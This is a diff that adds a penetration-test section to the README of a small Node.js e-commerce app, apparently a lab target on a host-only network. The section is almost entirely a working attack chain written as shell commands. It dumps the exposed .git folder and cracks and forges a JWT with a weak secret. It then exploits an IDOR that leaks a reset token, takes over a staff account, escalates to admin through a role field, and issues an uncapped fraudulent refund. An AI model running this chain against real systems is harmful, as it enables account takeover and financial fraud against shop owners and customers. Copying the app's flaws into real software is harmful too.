@@ -52,3 +52,67 @@ A small e-commerce web application built with Node.js, Express, PostgreSQL (Neon
 ## ImageMagick Thumbnail Generation
 
 `POST /admin/products/upload-image` calls ImageMagick's `convert` CLI to generate a `300x300` thumbnail. On Windows with ImageMagick 7, you can set `IMAGEMAGICK_BIN=magick` in `.env` if the legacy `convert` command is not on your `PATH`.
+
+
+## Penetration Test — Attack Chain
+
+Target: `192.168.100.10:3000` (Kali attacker VM, host-only network)
+
+```bash
+# ===== 0. Connectivity =====
+ping -c 2 192.168.100.10
+curl http://192.168.100.10:3000/
+
+# ===== 1. Recon =====
+curl http://192.168.100.10:3000/robots.txt
+curl http://192.168.100.10:3000/.git/HEAD
+git-dumper http://192.168.100.10:3000/.git/ ./dumped-src
+
+# ===== 2. JWT Foothold =====
+curl http://192.168.100.10:3000/register -X POST -H "Content-Type: application/json" \
+  -d '{"email":"me@test.com","password":"testpass1"}'
+
+curl http://192.168.100.10:3000/login -X POST -H "Content-Type: application/json" \
+  -d '{"email":"me@test.com","password":"testpass1"}'
+# -> copy the returned token as TOKEN
+
+# crack signing secret offline
+python3 jwt_tool.py <TOKEN> -C -d /usr/share/wordlists/rockyou.txt
+# -> confirms secret: shop123
+
+# forge token with verified:true
+python3 jwt_tool.py <TOKEN> -S hs256 -p "shop123" -I -pc verified -pv true
+# -> copy forged token as FORGED_TOKEN
+
+# ===== 3. IDOR — find leaked reset token =====
+for i in $(seq 1 10); do
+  echo "order $i:"
+  curl -s -H "Authorization: Bearer <FORGED_TOKEN>" http://192.168.100.10:3000/order/$i
+  echo
+done
+# -> order 2 leaks: reset_token=a1b2c3d4e5f6, owner support@shop.local
+
+# ===== 4. Account Takeover =====
+curl http://192.168.100.10:3000/reset-password -X POST -H "Content-Type: application/json" \
+  -d '{"token":"a1b2c3d4e5f6","newPassword":"newpass123"}'
+
+curl http://192.168.100.10:3000/staff-login -X POST -H "Content-Type: application/json" \
+  -d '{"email":"support@shop.local","password":"newpass123"}'
+# -> copy returned token as SUPPORT_TOKEN
+
+# ===== 5. Privilege Escalation =====
+curl http://192.168.100.10:3000/support/update-profile -X POST \
+  -H "Authorization: Bearer <SUPPORT_TOKEN>" -H "Content-Type: application/json" \
+  -d '{"role":"admin"}'
+
+curl http://192.168.100.10:3000/staff-login -X POST -H "Content-Type: application/json" \
+  -d '{"email":"support@shop.local","password":"newpass123"}'
+# -> copy returned token as ADMIN_TOKEN (role now admin)
+
+# ===== 6. Refund Abuse (Financial Fraud) =====
+curl http://192.168.100.10:3000/admin/refund -X POST \
+  -H "Authorization: Bearer <ADMIN_TOKEN>" -H "Content-Type: application/json" \
+  -d '{"amount":9999,"accountId":2}'
+# -> confirms refund issued with no re-auth, no cap, no log
+```
+
